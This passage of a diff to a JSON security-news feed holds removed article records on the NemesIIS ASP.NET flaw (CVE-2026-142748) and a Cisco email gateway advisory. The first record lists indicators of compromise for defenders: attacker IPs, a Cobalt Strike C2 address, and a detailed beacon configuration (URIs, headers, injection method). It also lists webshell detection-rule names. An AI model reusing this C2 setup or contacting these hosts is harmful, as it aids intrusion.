Application Gateway, or Application Gateway for Containers deployment. Select the instructions matching the service and ruleset version. These rules target known exploitation patterns and provide supplementary protection while security updates are deployed; they are not a substitute for patching. For the latest affected-product matrix, security updates, and remediation guidance, refer to Microsoft’s security advisory . Rapid7 customers Exposure Command, Vulnerability Management, and Nexpose Exposure Command, Vulnerability Management, and Nexpose customers can assess exposure to CVE-2026-142748 with authenticated vulnerability checks available in the December 8, 2026 content release. Intelligence Hub Customers leveraging Rapid7’s Intelligence Hub can access Suricata and Sigma detection rules for CVE-2026-142748. InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers have existing detection coverage through Rapid7's expansive library of detection rules. Rapid7 recommends installing the Insight Agent on all applicable hosts to ensure visibility into suspicious processes and proper detection coverage. The following detection rules are deployed and alerting on activity related to exploitation: Webshell - Discovery and User Enumeration Webshell - Commands Launched by Webserver Webshell - IIS Spawns CMD For Reconnaissance Indicators of compromise IP addresses Threat actor source IP addresses: 38.107.226[.]234 23.166.88[.]228 68.168.29[.]23 67.220.72[.]79 23.166.88[.]28 38.114.120[.]119 38.91.106[.]108 38.75.137[.]171 68.168.29[.]21 23.166.88[.]129 169.197.142[.]15 67.220.73[.]34 38.143.66[.]60 67.220.85[.]202 68.164.5[.]119 38.91.107[.]112 91.224.92[.]155 211.167.49[.]15 104.248.167[.]239 64.227.29[.]56 Cobalt Strike beacon C2: 38.33.137[.]165 Cobalt Strike config Beacon Version: Cobalt Strike 4.4 Payload Type: windows-beacon_http-reverse_http License ID: 987654321 [C2 & Network] Server: 38.33.137[.]165 Port: 21053 GET URI: /Swagger/Display/ver2/v9.26/cloud/2A8GE POST URI: /Swagger/Define/ver2/v4.01/cloud/XLNZ7 User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 Sleep / Jitter: 3000ms (18% jitter) Max Get Size: 16777854 Proxy Type: 2 (IE settings) [HTTP Traffic Artifacts] GET Headers: Accept: application/xhtml+xml, image/*, application/xml Accept-Language: sv-fi Accept-Encoding: gzip, * Cookie: 8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY=<XOR + NetBIOS uppercase Metadata> POST Headers: Accept: application/json, application/xhtml+xml, application/xml Accept-Language: it Accept-Encoding: identity, br POST Parameter: _SAGVRQVD=<XOR + Base64URL SessionId> [Host & Injection Behavior] SpawnTo (x64): %windir%\\sysnative\\werfault.exe SpawnTo (x86): %windir%\\syswow64\\svchost.exe -k wksvc Inject Perms: PAGE_READWRITE (initial) -> PAGE_EXECUTE_READ (final) Inject Method: NtMapViewOfSection + RtlUserThreadStart / LoadLibraryA Stage Cleanup: Enabled (bStageCleanup = 1) File hashes Wmdrb Sha256: 49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 Sha1: 184c24db0ae29cc0411c4e69675a94f40c16c224 MD5: 46c4c75c8187157b3ba1fdfa649a0ed0 User Agents Nemesiis-cve-2026-142748-weaponized NemesIIS-PoC NemesIIS-Killworld-Go/1.0 NemesIIS-Key-Go/1.0 Updates December 9, 2026 : Initial publication. December 9, 2026 : Added Intelligence Hub coverage. December 9, 2026 : Added the Rapid7 observed exploitation and Indicators of compromise section, added InsightIDR and Managed Detection and Response coverage. December 9, 2026 : Updated Overview section to reflect CVE addition to CISA KEV. December 11, 2026 : Updated IOCs with new IPs and User Agents. December 11, 2026 : Corrected an IOC, changing 67.220.7[.]79 to become 67.220.72[.]79 .",
-      "summary_excerpt": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. Th",
-      "threat_actors": [],
-      "title": "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://thehackernews.com/2026/12/critical-aspnet-nemesiis-flaw-draws.html",
-      "cves": [
-        "CVE-2026-142748"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-09T21:10:06.285777+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-39733d752a9cdc230f037033",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:39733d752a9cdc230f037033",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-09T20:26:24+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "The Hacker News",
-      "summary": "A newly patched critical security flaw impacting classic ASP.NET is already witnessing active exploitation efforts in the wild, less than 24 hours of public disclosure. The vulnerability in question is CVE-2026-142748 (CVSS score: 9.8), a case of unauthenticated remote code execution affecting Microsoft Internet Information Services (IIS) servers that have ASP.NET enabled. .NET 5+ and .NET Core",
-      "summary_excerpt": "A newly patched critical security flaw impacting classic ASP.NET is already witnessing active exploitation efforts in the wild, less than 24 hours of public disclosure. The vulnerability in question is CVE-2026-142748 (CVSS score: 9.8), a case of unauthenticated remote code execution affecting Microsoft Internet Information Services (IIS) servers that have ASP.NET enabled. .NET 5+ and .NET Core",
-      "threat_actors": [],
-      "title": "Critical ASP.NET NemesIIS Flaw Draws Exploitation Attempts Just Hours After Disclosure"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability",
-      "cves": [
-        "CVE-2026-105519",
-        "CVE-2026-142748",
-        "CVE-2026-145705"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-09T22:38:25.706073+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-3c88ca6b0cb34dcf76deffcf",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:3c88ca6b0cb34dcf76deffcf",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-09T20:55:05+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Wiz Blog",
-      "summary": "Detect and mitigate NemesIIS (CVE-2026-142748), IIS2Bleed (CVE-2026-145705) and CVE-2026-105519: IIS and ASP.NET vulnerabilities targeted in the wild.",
-      "summary_excerpt": "Detect and mitigate NemesIIS (CVE-2026-142748), IIS2Bleed (CVE-2026-145705) and CVE-2026-105519: IIS and ASP.NET vulnerabilities targeted in the wild.",
-      "threat_actors": [],
-      "title": "NemesIIS and IIS2Bleed - IIS and ASP.NET Vulnerabilities Targeted in the Wild: Everything you need to know"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet",
-      "cves": [
-        "CVE-2026-142748"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-10T02:09:29.118766+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-601afef2470b21f65493c166",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:601afef2470b21f65493c166",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-09T21:00:00+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "NCSC UK",
-      "summary": "The NCSC is urging UK organisations to take immediate action to mitigate CVE-2026-142748, a critical vulnerability affecting Microsoft .NET Framework ASP.NET.",
-      "summary_excerpt": "The NCSC is urging UK organisations to take immediate action to mitigate CVE-2026-142748, a critical vulnerability affecting Microsoft .NET Framework ASP.NET.",
-      "threat_actors": [],
-      "title": "Active exploitation of vulnerability affecting Microsoft .NET Framework ASP.NET"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Secure%20Email%20Gateway%20Code%20Injection%20Vulnerability%26vs_k=1",
-      "cves": [
-        "CVE-2026-131530"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-10T02:09:14.582146+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-6d82503d28910cfd41c07804",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:6d82503d28910cfd41c07804",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        },
-        {
-          "color_family": "neutral",
-          "key": "cloud_security",
-          "label": "Cloud Security"
-        }
-      ],
-      "published_at": "2026-12-10T01:00:00+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Cisco PSIRT Security Advisories",
-      "summary": "A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to command execution with root privileges on the underlying operating system. Note: Cisco has assigned this security advisory a Security Impact Rating (SIR) of Critical rather than Medium as the score indicates. The overall impact is the result of a chain of weaknesses that are individually evaluated at most as Medium and that, if combined, could result in an attacker elevating privileges to root . The fixed software that is mentioned in this advisory blocks the whole attack chain. Cisco has released software updates that address this vulnerability. There are no workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW <br/>Security Impact Rating: Critical <br/>CVE: CVE-2026-131530",
-      "summary_excerpt": "A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to c",
-      "threat_actors": [],
-      "title": "Cisco Secure Email Gateway Code Injection Vulnerability"
     }
   ],
   "timeseries_status": {
@@ -948,32 +959,32 @@
     }
   },
   "ticker_items": [
-    "【LATEST #1】Police seize Chaos ransomware sites, confirm link to BlackSuit",
-    "【HOTTEST #1 / Heat 75】Exploit-Agnostic WebShell Detections: How Rapid7 Caught NemesIIS (CVE-2026-142748) on Day Zero",
-    "【LATEST #2】Two new ways Elastic Defend protects endpoints: Linux ransomware behavior blocking and custom YARA memory scanning",
-    "【HOTTEST #2 / Heat 75】Preventing Active NemesIIS (CVE-2026-142748) Exploitation with the Wiz Runtime Sensor",
-    "【LATEST #3】Vulnerabilities in six countries’ immigration systems allow broad access to passports",
-    "【HOTTEST #3 / Heat 67.5】Palo Alto Firewalls Targeted via Newly Patched SAML Vulnerability",
-    "【LATEST #4】Exploit-Agnostic WebShell Detections: How Rapid7 Caught NemesIIS (CVE-2026-142748) on Day Zero",
-    "【HOTTEST #4 / Heat 67.5】Microsoft rushes out emergency patch for new exploited IIS vulnerability (CVE-2026-105519)",
-    "【LATEST #5】Preventing Active NemesIIS (CVE-2026-142748) Exploitation with the Wiz Runtime Sensor",
-    "【HOTTEST #5 / Heat 67.5】Hitachi Advanced DatabaseにおけるApache Thriftの脆弱性（CVE-2026-55969）"
+    "【LATEST #1】NemesIIS Exploitation Surges as Attackers Hunt for ASP.NET Keys",
+    "【HOTTEST #1 / Heat 75】Hackers Exploit Critical Vite Flaw to Deploy Havoc via Shellcode Hidden in Battery Chemistry Data",
+    "【LATEST #2】Czech government shuts down IT systems to contain cyberattack",
+    "【HOTTEST #2 / Heat 75】Exploit-Agnostic WebShell Detections: How Rapid7 Caught NemesIIS (CVE-2026-142748) on Day Zero",
+    "【LATEST #3】Unpatched critical orjson Python library flaws allow code execution",
+    "【HOTTEST #3 / Heat 75】Preventing Active NemesIIS (CVE-2026-142748) Exploitation with the Wiz Runtime Sensor",
+    "【LATEST #4】Police seize Chaos ransomware sites, confirm link to BlackSuit",
+    "【HOTTEST #4 / Heat 67.5】Palo Alto Firewalls Targeted via Newly Patched SAML Vulnerability",
+    "【LATEST #5】Two new ways Elastic Defend protects endpoints: Linux ransomware behavior blocking and custom YARA memory scanning",
+    "【HOTTEST #5 / Heat 67.5】Microsoft rushes out emergency patch for new exploited IIS vulnerability (CVE-2026-105519)"
   ],
   "heat_history_evidence": {
     "source": "observed_hourly_news_gui_snapshots",
-    "first_as_of": "2026-12-08T18:00:00+00:00",
-    "last_as_of": "2026-12-11T18:00:00+00:00",
+    "first_as_of": "2026-12-08T19:00:00+00:00",
+    "last_as_of": "2026-12-11T19:00:00+00:00",
     "unique_snapshots_used": 73,
     "span_hours": 72.0,
     "skipped_invalid_snapshots": 0,
     "history_db_modified": false
   },
   "news_gui_mode": "news_current_heat_readonly_v1",
-  "news_as_of": "2026-12-11T18:00:00+00:00",
-  "heat_as_of": "2026-12-11T18:00:00+00:00",
+  "news_as_of": "2026-12-11T19:00:00+00:00",
+  "heat_as_of": "2026-12-11T19:00:00+00:00",
   "heat_status": "CURRENT_READ_ONLY",
   "heat_history_status": "OBSERVED_SNAPSHOTS",
-  "news_catalog_count": 32498,
-  "last_published_at": "2026-12-12T03:04:17.796576+09:00",
-  "publication_slot_jst": "2026-12-12T03:00:00+09:00"
+  "news_catalog_count": 32503,
+  "last_published_at": "2026-12-12T04:04:28.310622+09:00",
+  "publication_slot_jst": "2026-12-12T04:00:00+09:00"
 }
